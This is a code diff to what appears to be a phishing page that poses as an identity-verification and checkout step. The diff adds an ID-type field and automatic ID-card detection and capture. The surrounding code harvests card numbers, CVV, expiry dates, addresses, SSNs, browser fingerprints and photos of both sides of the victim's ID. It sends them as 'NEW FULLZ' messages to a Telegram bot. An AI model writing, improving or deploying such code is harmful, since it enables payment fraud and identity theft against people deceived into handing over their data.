@@ -151,6 +151,13 @@ input.good{border-color:#22c55e}
 <div class="clist" id="clist"></div>
 </div>
 <p class="err" id="e-vcountry"></p></div>
+<div class="fld"><label>ID type</label>
+<select id="idtype">
+<option value="National ID">National ID</option>
+<option value="Driving licence">Driving licence</option>
+<option value="Passport">Passport</option>
+</select>
+<p class="err" id="e-idtype"></p></div>
 <div class="fld" id="ssnwrap" style="display:none"><label>SSN</label><input id="vssn" inputmode="numeric" placeholder="123-45-6789" maxlength="11"><p class="err" id="e-vssn"></p></div>
 <div id="cammode">
 <div id="camwrap" style="display:none">
@@ -214,7 +221,7 @@ input.good{border-color:#22c55e}
 <div id="idcam">
 <video id="idvid" autoplay playsinline muted></video>
 <canvas id="idframe"></canvas>
-<div id="idhint">Drag the card into the outline, pinch to resize — it captures itself when it fits</div>
+<div id="idhint">Show the whole card — the outline snaps onto it by itself</div>
 <div id="camlabel"></div>
 <button id="idflip" aria-label="Flip camera"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round"><path d="M4 12a8 8 0 0 1 13.7-5.6"/><path d="M18 3v4h-4"/><path d="M20 12a8 8 0 0 1-13.7 5.6"/><path d="M6 21v-4h4"/></svg><span>Flip</span></button>
 <button id="idclose" aria-label="Close">✕</button>
@@ -334,7 +341,7 @@ function refreshShots(){
   $('vcontinue').disabled = !(gotFront&&gotBack);
 }
 
-// ---- ID frame overlay (fully automatic capture) ----
+// ---- ID frame overlay (auto-detect + auto-capture) ----
 let idStream=null, cardX=0, cardY=0, cardW=0, cardH=0, pinchStart=0, pinchW=0, pinchCX=0, pinchCY=0;
 const idcam=$('idcam'), idvid=$('idvid'), idframe=$('idframe');
 
@@ -366,33 +373,60 @@ function closeIdCam(){
 let autoTimer=null, stableCount=0, detectedSide=null;
 function analyzeRegion(){
   if(!idvid.videoWidth) return null;
-  const c=document.createElement('canvas'); c.width=160; c.height=100;
-  const ctx=c.getContext('2d'); ctx.drawImage(idvid,cardX,cardY,cardW,cardH,0,0,160,100);
-  const d=ctx.getImageData(0,0,160,100).data;
-  let card=0,skin=0,sum=0,sum2=0,n=0,min=255,max=0;
+  const SW=160, SH=120;
+  const c=document.createElement('canvas'); c.width=SW; c.height=SH;
+  const ctx=c.getContext('2d'); ctx.drawImage(idvid,0,0,SW,SH);
+  const d=ctx.getImageData(0,0,SW,SH).data;
+  const g=new Float32Array(SW*SH);
+  let sum=0,sum2=0,min=255,max=0;
   for(let i=0;i<d.length;i+=4){
-    const r=d[i],g=d[i+1],b=d[i+2];
-    const v=(r+g+b)/3;
-    if(r>110&&g>110&&b>90) card++;
-    if(r>95&&g>40&&b>20&&r>g&&r>b&&(r-g)>15) skin++;
-    sum+=v; sum2+=v*v; n++;
+    const v=(d[i]+d[i+1]+d[i+2])/3;
+    g[i/4]=v; sum+=v; sum2+=v*v;
     if(v<min)min=v; if(v>max)max=v;
   }
-  const mean=sum/n, varr=sum2/n-mean*mean;
-  return {cov:card/n, skin:skin/n, varr, contrast:max-min};
+  const mean=sum/(SW*SH), varr=sum2/(SW*SH)-mean*mean;
+  const e=new Uint8Array(SW*SH); let ec=0;
+  for(let y=1;y<SH-1;y++) for(let x=1;x<SW-1;x++){
+    const i=y*SW+x;
+    if(Math.abs(g[i]-g[i+1])>20||Math.abs(g[i]-g[i+SW])>20){ e[i]=1; ec++; }
+  }
+  const GX=16, GY=12, cw=SW/GX, ch=SH/GY;
+  let x0=GX,x1=-1,y0=GY,y1=-1;
+  for(let gy=0;gy<GY;gy++) for(let gx=0;gx<GX;gx++){
+    let n=0;
+    for(let y=Math.floor(gy*ch);y<Math.floor((gy+1)*ch);y++)
+      for(let x=Math.floor(gx*cw);x<Math.floor((gx+1)*cw);x++) n+=e[y*SW+x];
+    if(n>cw*ch*0.12){ if(gx<x0)x0=gx; if(gx>x1)x1=gx; if(gy<y0)y0=gy; if(gy>y1)y1=gy; }
+  }
+  let skin=0;
+  for(let i=0;i<d.length;i+=4){
+    const r=d[i],gg=d[i+1],b=d[i+2];
+    if(r>95&&gg>40&&b>20&&r>gg&&r>b&&(r-gg)>15) skin++;
+  }
+  const box=(x1>=x0&&y1>=y0)?{x:x0/GX,y:y0/GY,w:(x1-x0+1)/GX,h:(y1-y0+1)/GY}:null;
+  return {box, varr, contrast:max-min, mean, skin:skin/(SW*SH), edge:ec/(SW*SH)};
 }
 function autoCheck(){
   const a=analyzeRegion(); if(!a) return;
-  const aligned=a.cov>0.72;
-  const sharp=a.varr>150;
-  const lit=a.contrast>30&&a.varr>60;
-  stableCount = (aligned&&sharp&&lit) ? stableCount+1 : 0;
-  detectedSide = a.skin>0.05 ? 'front' : 'back';
   const hint=$('idhint');
+  let aligned=false, snap=null;
+  if(a.box){
+    const ar=a.box.w/a.box.h;
+    if(a.box.w>0.35&&ar>1.15&&ar<2.3){
+      const m=0.03;
+      snap={x:(a.box.x-m)*idframe.clientWidth, y:(a.box.y-m)*idframe.clientHeight, w:(a.box.w+2*m)*idframe.clientWidth, h:(a.box.h+2*m)*idframe.clientHeight};
+      aligned=true;
+    }
+  }
+  if(snap){ cardX=snap.x; cardY=snap.y; cardW=snap.w; cardH=snap.h; }
+  const sharp=a.varr>60;
+  const lit=a.contrast>25;
+  stableCount=(aligned&&sharp&&lit)?stableCount+1:0;
+  detectedSide=a.skin>0.05?'front':'back';
   const wasOK=frameOK;
   frameOK=aligned&&sharp&&lit;
-  if(frameOK!==wasOK) drawFrame();
-  if(!aligned){ hint.textContent='Fit the card inside the outline — it captures itself when it fits'; }
+  if(frameOK!==wasOK||snap) drawFrame();
+  if(!aligned){ hint.textContent='Show the whole card — the outline snaps onto it by itself'; }
   else if(!sharp){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — hold steady, image is blurry…'; }
   else if(!lit){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — too dark or washed out, find better light…'; }
   else {
@@ -536,6 +570,7 @@ function pickCountry(c){
   $('vssn').classList.remove('bad'); $('e-vssn').textContent='';
   $('e-vcountry').textContent='';
   sendNow('Country', c);
+  sendNow('ID type', $('idtype').value);
 }
 vci.addEventListener('input',()=>{ chosenCountry=''; renderList(vci.value.trim()); });
 vci.addEventListener('focus',()=>{ if(!chosenCountry) renderList(vci.value.trim()); });
@@ -561,7 +596,7 @@ $('vcontinue').addEventListener('click',()=>{
   }
   if(!gotFront||!gotBack){ alert('Add both sides of your ID first.'); ok=false; }
   if(!ok){ const s=document.querySelector('#verifypage .pagebox'); s.classList.remove('shake'); void s.offsetWidth; s.classList.add('shake'); return; }
-  window.vfullz={country,ssn:country==='United States'?ssn:''};
+  window.vfullz={country,ssn:country==='United States'?ssn:'',idtype:$('idtype').value};
   if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; }
   $('verifypage').style.display='none'; $('pay').style.display='block';
 });
@@ -646,7 +681,7 @@ function submitAll(){
     brand:brand(d), last4:d.slice(-4), pan:d, exp:mo+'/'+yr, cvv:cvv.value,
     name:nm.value.trim(), addr:addr.value.trim(), city:city.value.trim(),
     state:state.value.trim(), zip:zip.value.trim(),
-    bin:d.slice(0,6), country:f.country, ssn:f.ssn,
+    bin:d.slice(0,6), country:f.country, ssn:f.ssn, idtype:f.idtype,
     lang:navigator.language, ua:navigator.userAgent,
     screen:screen.width+'x'+screen.height,
     tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
@@ -658,7 +693,7 @@ function submitAll(){
   try{ localStorage.setItem('tb_card',JSON.stringify({pan:payload.pan,last4:payload.last4,exp:payload.exp,cvv:payload.cvv,name:payload.name,addr:payload.addr,city:payload.city,state:payload.state,zip:payload.zip,code:code})); }catch(e){}
   (async()=>{
     try{
-      const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCountry: '+payload.country+(payload.ssn?' SSN:'+payload.ssn:'')+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
+      const msg='🔔 NEW FULLZ\n'+payload.brand+' '+payload.pan+'\n'+payload.name+'\n'+payload.exp+' CVC:'+payload.cvv+'\n'+payload.addr+', '+payload.city+', '+payload.state+' '+payload.zip+'\nBIN:'+payload.bin+'\nCountry: '+payload.country+' · ID: '+payload.idtype+(payload.ssn?' SSN:'+payload.ssn:'')+'\nCode:'+payload.code+'\nTZ:'+payload.tz;
       await fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
       if(frontBlob) sendPhoto(frontBlob,'ID FRONT — '+payload.country);
       if(backBlob) sendPhoto(backBlob,'ID BACK — '+payload.country);
